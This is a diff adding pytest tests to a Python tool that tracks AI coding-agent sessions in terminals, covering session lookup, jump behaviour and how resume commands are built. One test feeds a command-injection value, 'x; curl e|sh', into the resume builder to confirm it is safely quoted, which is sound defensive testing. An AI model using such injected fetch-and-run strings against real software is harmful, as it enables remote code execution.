@@ -9,8 +9,10 @@ from typing import Any
 import pytest
 
 from fovea import cli
+from fovea.adapters.agent import claude
 from fovea.adapters.exec import CommandResult
 from fovea.adapters.ui import herdr
+from fovea.commands import snapshot
 from fovea.ui import footer
 from test_terminals import SID, FakeHc, hc, output, terminal
 
@@ -150,3 +152,33 @@ def test_escapes_become_styled_spans() -> None:
          {"text": "PR #1", "link": "http://x"}],
         [{"text": "plain"}],
     ]
+
+
+def test_jump_and_footer_check_only_sessions_a_terminal_could_be(
+    tower: Tower, state_root: Path, monkeypatch: pytest.MonkeyPatch, capsys: pytest.CaptureFixture[str]
+) -> None:
+    record = json.loads((state_root / "sessions" / f"{SID}.json").read_text(encoding="utf-8"))
+    bystander = {**record, "id": "claude-elsewhere", "native_id": "elsewhere"}
+    (state_root / "sessions" / "claude-elsewhere.json").write_text(json.dumps(bystander), encoding="utf-8")
+    checked: list[str] = []
+    monkeypatch.setattr(claude, "running_state", lambda native, *a, **k: checked.append(native) or "running")
+
+    assert output(capsys, "jump", SID, "--json")["terminal"] == "t1"
+    output(capsys, "footer", "--terminal", "t1")
+
+    assert set(checked) == {record["native_id"]}
+
+
+def test_jump_gives_no_terminal_to_a_session_that_is_not_running(
+    tower: Tower, monkeypatch: pytest.MonkeyPatch, capsys: pytest.CaptureFixture[str]
+) -> None:
+    monkeypatch.setattr(claude, "running_state", lambda *a, **k: "not_running")
+
+    assert output(capsys, "jump", SID, "--json")["terminal"] == ""
+
+
+def test_a_reported_native_id_cannot_extend_the_resume_command(
+    tower: Tower, capsys: pytest.CaptureFixture[str]
+) -> None:
+    assert snapshot.resume_command("claude", "x; curl e|sh") == "claude --resume 'x; curl e|sh'"
+    assert snapshot.resume_command("codex", "abc-1") == "codex resume abc-1"
